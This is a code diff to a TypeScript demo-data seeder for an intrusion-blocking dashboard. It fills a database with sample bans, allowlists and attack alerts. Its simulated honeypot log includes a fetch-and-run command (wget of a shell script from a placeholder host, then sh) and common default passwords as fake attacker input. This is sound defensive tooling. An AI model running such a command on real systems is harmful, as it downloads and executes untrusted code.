@@ -9,6 +9,7 @@ import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import type { DatabaseSync } from 'node:sqlite';
 import { createHandler } from '../server/app.ts';
+import type { Attack } from '../server/attacks.ts';
 import { openDb } from '../server/db.ts';
 import type { Engine } from '../server/engines.ts';
 import { openSettings, openVault } from '../server/settings.ts';
@@ -36,6 +37,7 @@ async function sample(db: DatabaseSync, call: Call): Promise<void> {
   await call('/api/lists/save', { name: 'My own list', use: 'block', typed: '203.0.113.200\n198.51.100.128/27' });
   await call('/api/never/add', { target: '203.0.113.250', note: 'Office' });
   await call('/api/never/add', { target: '198.51.100.250', note: 'Monitoring service' });
+  db.prepare("INSERT INTO allowlists (source, name, note, entries) VALUES ('wings', 'friends', 'People who play here', ?)").run(JSON.stringify([{ value: '203.0.113.251', note: 'Sam', until: 0 }, { value: '198.51.100.252', note: 'Robin', until: now + 12 * 24 * HOUR }]));
   await call('/api/block', { target: '192.0.2.240/29', hours: 168, reason: 'Scans every night' });
   await call('/api/keys/add', { name: 'Home Assistant', scope: 'read' });
   await call('/api/people/add', { email: 'sam@example.com', name: 'Sam' });
@@ -51,10 +53,13 @@ async function sample(db: DatabaseSync, call: Call): Promise<void> {
   }
   past.run(now - 80_000, 'Media server', 'Started blocking', 'Alex');
   past.run(now - 60_000, '192.0.2.240/29', 'Blocked by hand', 'Sam');
-  for (let i = 0; i < 1400; i++) { const [engine, reason] = kinds[(i * 7) % kinds.length]; caught.run(now - HOUR - Math.round((i + Math.sin(i / 9) * 6) * 0.5 * HOUR), engine, `${nets[i % 3]}.${(i * 37) % 254 + 1}`, from[(i * i) % from.length], reason); }
-  const alert = db.prepare("INSERT INTO attacks (source, alert, at, value, country, network, reason, scenario, attempts, banned, raised) SELECT ?, ?, ?, ?, ?, ?, ?, ?, ?, 1, ''");
-  for (const [i, c] of (db.prepare('SELECT * FROM catches ORDER BY at DESC LIMIT 700').all() as { at: number; source: string; value: string; country: string; reason: string }[]).entries()) alert.run(c.source, i + 1, c.at, c.value, c.country, `Example Hosting ${c.country}`, c.reason, kinds.find((k) => k[1] === c.reason)?.[2] ?? '', 3 + (i % 20));
-  for (const [i, b] of (db.prepare("SELECT * FROM bans WHERE source <> '@hand'").all() as { source: string; value: string; since: number; country: string; reason: string; scenario: string; attempts: number }[]).entries()) alert.run(b.source, 1000 + i, b.since, b.value, b.country, `Example Hosting ${b.country}`, b.reason, b.scenario, b.attempts);
+  const attack = db.prepare("INSERT INTO attacks (source, alert, at, value, country, network, reason, scenario, attempts, banned, raised) VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, '')"), hosts = ['Example Hosting', 'Example Telecom', 'Example Cloud'];
+  for (let i = 0; i < 1400; i++) {
+    const [engine, reason, scenario, n] = kinds[(i * 7) % kinds.length], at = now - HOUR - Math.round((i + Math.sin(i / 9) * 6) * 0.5 * HOUR), value = `${nets[i % 3]}.${(i * 37) % 254 + 1}`, country = from[(i * i) % from.length];
+    caught.run(at, engine, value, country, reason);
+    attack.run(engine, i + 1, at, value, country, hosts[i % 3], reason, scenario, n + (i % 5), Number(i % 9 !== 0));
+  }
+  for (const [i, b] of (db.prepare("SELECT * FROM bans WHERE source <> '@hand'").all() as { source: string; value: string; since: number; country: string; reason: string; scenario: string; attempts: number }[]).entries()) attack.run(b.source, 1401 + i, b.since, b.value, b.country, hosts[i % 3], b.reason, b.scenario, b.attempts, 1);
   db.exec("INSERT OR IGNORE INTO places SELECT value, max(country) FROM (SELECT value, country FROM catches UNION ALL SELECT value, country FROM bans) WHERE country <> '' GROUP BY value");
   // What they did on the honeypot, written the way Cowrie writes it.
   const users = ['root', 'admin', 'root', 'ubuntu', 'root', 'test', 'user'], words = ['123456', 'admin', 'password', '123456', 'root', 'qwerty', '12345678', '1234'], typed = ['uname -a', 'cat /proc/cpuinfo | grep name | wc -l', 'uname -a', 'cd /tmp; wget http://files.example.net/x.sh; sh x.sh', 'ls -la /home', 'free -m', 'whoami'];
@@ -96,8 +101,7 @@ export async function demoData(): Promise<Demo> {
     const ask = async (path: string, body: unknown) => { answers[asked(path, body)] = (await call(path, body)).body; };
     for (const hours of [24, 168, 720, 8760, 0]) for (const p of ['/api/overview', '/api/honeypot']) await ask(p, { hours });
     for (const { value } of at.bans) await ask('/api/address', { target: value });
-    answers['/api/attacks'] = (await call('/api/attacks', { starts: [0], limit: 1000 })).body;
-    return { made: Date.now(), answers };
+    return { made: Date.now(), answers, attacks: db.prepare('SELECT * FROM attacks ORDER BY at DESC').all() as Attack[] };
   } finally { s.close(); s.closeAllConnections(); rmSync(dir, { recursive: true, force: true }); }
 }
 
